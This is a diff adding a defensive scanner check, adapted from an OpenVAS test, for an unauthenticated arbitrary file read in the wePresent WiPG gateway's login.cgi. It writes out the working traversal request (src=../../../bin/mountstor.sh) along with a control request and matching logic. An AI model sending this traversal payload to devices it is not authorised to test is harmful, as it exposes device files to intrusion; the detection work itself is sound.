@@ -1,0 +1,97 @@
+# wePresent WiPG — arbitrary file read through login.cgi (src parameter)
+#
+# /cgi-bin/login.cgi of the wePresent WiPG wireless presentation gateway includes the file named by the
+# src parameter without confining it, so a ../ path returns any file the web server can read, without
+# logging in.
+#
+# Detection (read-only): GET /cgi-bin/login.cgi?lang=en&src=../../../bin/mountstor.sh and match the
+# LOGFILE= assignment of that shell script at the start of a line. A control request for an absent
+# random directory that still ends with mountstor.sh must not return it (a responder that returns the same
+# content for every src, or keys on the file name, is not reported; fail-closed: no control reply, no
+# finding). QoD 75 (response analysis).
+#
+# Source: OpenVAS/Greenbone NVT 2017/gb_wepresent_wipg_mult_vuln.nasl (GPL-2.0-only).
+uid: fc239a40-a2d2-47c1-a1c2-5ce063ba9535
+name: "wePresent WiPG login.cgi arbitrary file read"
+description: |
+  The login.cgi script of wePresent WiPG presentation gateways reads the file named by its src parameter
+  without confining it to the web folder, so an unauthenticated attacker reads files of the device.
+
+  The test requests login.cgi with a ../ path to the /bin/mountstor.sh script and reports the finding when
+  the reply holds that script's LOGFILE= assignment. A control request for an absent random directory
+  ending with the same file name must not return it, so a server that answers every request with the same
+  content is not reported. Only that vendor script is read and its content is not copied into the evidence.
+cves: []
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [wepresent, wipg, path-traversal, file-read, unauthenticated]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.wepresentwifi.com/"
+  # OpenVAS/Greenbone NASL 2017/gb_wepresent_wipg_mult_vuln.nasl (GPL-2.0-only)
+
+steps:
+  - id: init-ctrl
+    action: set_var
+    var_name: ctrl_r
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctrl-hit
+    action: set_var
+    var_name: ctrl_hit
+    var_value: false
+
+  - id: read
+    action: http_request
+    method: GET
+    path: "/cgi-bin/login.cgi?lang=en&src=../../../bin/mountstor.sh"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: read_r
+
+  - id: read-content
+    action: match
+    source: read_r.body
+    pattern: "(?m)^LOGFILE="
+    condition: "read_r.status == 200"
+    store_as: read_m
+
+  - id: control
+    action: http_request
+    method: GET
+    path: "/cgi-bin/login.cgi?lang=en&src=../../../noctis-absent-{{oob_token}}/mountstor.sh"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: "read_r.status == 200 && read_m.matched"
+    store_as: ctrl_r
+
+  - id: control-content
+    action: match
+    source: ctrl_r.body
+    pattern: "(?m)^LOGFILE="
+    condition: "ctrl_r.status != 0"
+    on_match:
+      set_vars:
+        ctrl_hit: true
+
+  - id: report
+    action: match
+    source: read_r.body
+    pattern: "(?m)^LOGFILE="
+    condition: "read_r.status == 200 && read_m.matched && ctrl_r.status != 0 && ctrl_hit == false"
+    on_match:
+      finding:
+        title: "wePresent WiPG login.cgi arbitrary file read"
+        description: "A GET to login.cgi with a ../ path in the src parameter returned the content of /bin/mountstor.sh, while the same request for an absent file did not. The same flaw reads other files the web server can read."
+        remediation: "Update the wePresent WiPG firmware to a release that fixes login.cgi, and do not expose the device's web interface to untrusted networks."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET /cgi-bin/login.cgi?lang=en&src=../../../bin/mountstor.sh returned the LOGFILE= line of the script; control for an absent file returned none"
+      stop: true
